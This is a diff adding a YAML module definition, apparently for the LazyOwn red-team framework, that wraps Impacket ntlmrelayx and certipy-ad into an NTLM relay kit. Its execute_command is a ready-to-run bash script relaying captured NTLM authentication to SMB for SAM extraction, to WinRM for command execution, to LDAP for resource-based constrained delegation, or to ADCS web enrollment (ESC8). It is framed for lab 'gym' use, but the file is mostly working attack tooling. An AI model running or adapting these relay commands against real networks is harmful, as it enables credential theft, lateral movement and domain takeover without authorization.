@@ -1,0 +1,44 @@
+name: ntlm_relay_kit
+description: |
+  Impacket NTLM relay kit for the credential-less gym paths: relays captured
+  NTLM authentication to SMB (SAM extraction), WinRM (SYSTEM execution), LDAP
+  (RBCD via --delegate-access) or ADCS web enrollment (ESC8). Consumed by the
+  win_ntlm_relay_* YAML exploits and the apt_winbox_relay / apt_ad_lab_relay
+  chains. Human usage:
+
+    ntlm_relay_kit mode=smb rhost=172.17.0.2
+    ntlm_relay_kit mode=winrm rhost=172.17.0.2 --arg1 "net user"
+    ntlm_relay_kit mode=ldap rhost=172.17.0.2 delegate=1
+    ntlm_relay_kit mode=adcs rhost=172.17.0.2
+author: LazyOwn RedTeam
+version: "1.0"
+enabled: true
+update: true
+params:
+  - name: mode
+    type: string
+    required: false
+    default: smb
+    description: Relay target mode (smb, winrm, ldap, adcs).
+  - name: rhost
+    type: string
+    required: false
+    description: Relay target host (defaults to live rhost).
+os: any
+trigger: [microsoft-ds, smb, winrm, wsman, ldap]
+category: 08. Lateral Movement
+tool:
+  name: NTLM Relay Kit
+  repo_url: https://github.com/fortra/impacket.git
+  install_path: external/.exploit/impacket
+  args:
+    arg1: whoami
+  execute_command: >
+    bash -c 'printf "{rhost}\n" > /tmp/lazyown_relay_targets.txt;
+    case "{mode}" in
+      smb)    impacket-ntlmrelayx --no-http-server --no-wsman-server --no-ldap-server -tf /tmp/lazyown_relay_targets.txt -smb2support -c "{arg1}" ;;
+      winrm)  printf "http://{rhost}@5985/wsman\n" > /tmp/lazyown_relay_targets.txt; impacket-ntlmrelayx --no-smb-server --no-ldap-server --no-wsman-server -tf /tmp/lazyown_relay_targets.txt -c "{arg1}" ;;
+      ldap)   impacket-ntlmrelayx --no-smb-server --no-http-server --no-wsman-server --delegate-access -tf /tmp/lazyown_relay_targets.txt ;;
+      adcs)   certipy-ad relay -target "{rhost}" ;;
+      *) printf "mode must be smb|winrm|ldap|adcs\n"; exit 2 ;;
+    esac'
